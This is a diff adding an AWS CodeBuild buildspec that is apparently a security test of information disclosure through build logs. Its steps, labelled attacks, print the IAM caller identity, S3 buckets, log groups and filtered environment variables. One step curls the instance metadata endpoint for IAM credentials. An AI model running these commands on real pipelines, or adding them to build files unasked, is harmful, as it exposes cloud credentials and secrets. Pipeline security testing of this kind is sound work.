@@ -1,0 +1,60 @@
+version: 0.2
+
+# Test Case 2: Information Disclosure (Log Leaking)
+phases:
+  install:
+    runtime-versions:
+      python: 3.11
+    commands:
+      - echo "Installing dependencies"
+      - pip install -r requirements.txt
+
+  pre_build:
+    commands:
+      - echo "=== TEST CASE 2 - INFORMATION DISCLOSURE ==="
+
+  build:
+    commands:
+      - echo "=== TEST CASE 2 - INFORMATION DISCLOSURE ==="
+      - echo "SENSITIVE_DATA_LEAK_START"
+
+      - echo "=== ATTACK 1 - Extracting IAM Role Information ==="
+      - aws sts get-caller-identity
+      - echo "CALLER_IDENTITY_LEAKED"
+
+      - echo "=== ATTACK 2 - Listing All S3 Buckets ==="
+      - aws s3 ls
+      - echo "S3_BUCKETS_ENUMERATED"
+
+      - echo "=== ATTACK 3 - Reading CloudWatch Logs ==="
+      - aws logs describe-log-groups --max-items 10
+      - echo "LOG_GROUPS_DISCOVERED"
+
+      - echo "=== ATTACK 4 - Dumping Build Environment ==="
+      - printenv | grep -E "CODEBUILD|AWS|GITHUB" | sort
+      - echo "ENVIRONMENT_VARIABLES_EXPOSED"
+
+      - echo "=== ATTACK 5 - Extracting Repository Contents ==="
+      - echo "Source code structure:"
+      - find . -type f -name "*.py" -o -name "*.yml" -o -name "*.yaml" | head -20
+      - cat requirements.txt 2>/dev/null || echo "No requirements.txt"
+      - echo "SOURCE_CODE_LEAKED"
+
+      - echo "=== ATTACK 6 - Network Reconnaissance ==="
+      - curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/ || echo "Metadata endpoint blocked"
+      - echo "METADATA_ACCESS_ATTEMPTED"
+
+      - echo "SENSITIVE_DATA_LEAK_END"
+      - echo "Building application"
+      - python -m py_compile app.py
+
+  post_build:
+    commands:
+      - echo "=== TEST COMPLETE ==="
+      - echo "Check logs for exposed credentials and sensitive data"
+
+artifacts:
+  files:
+    - app.py
+    - requirements.txt
+  name: security-test-artifact
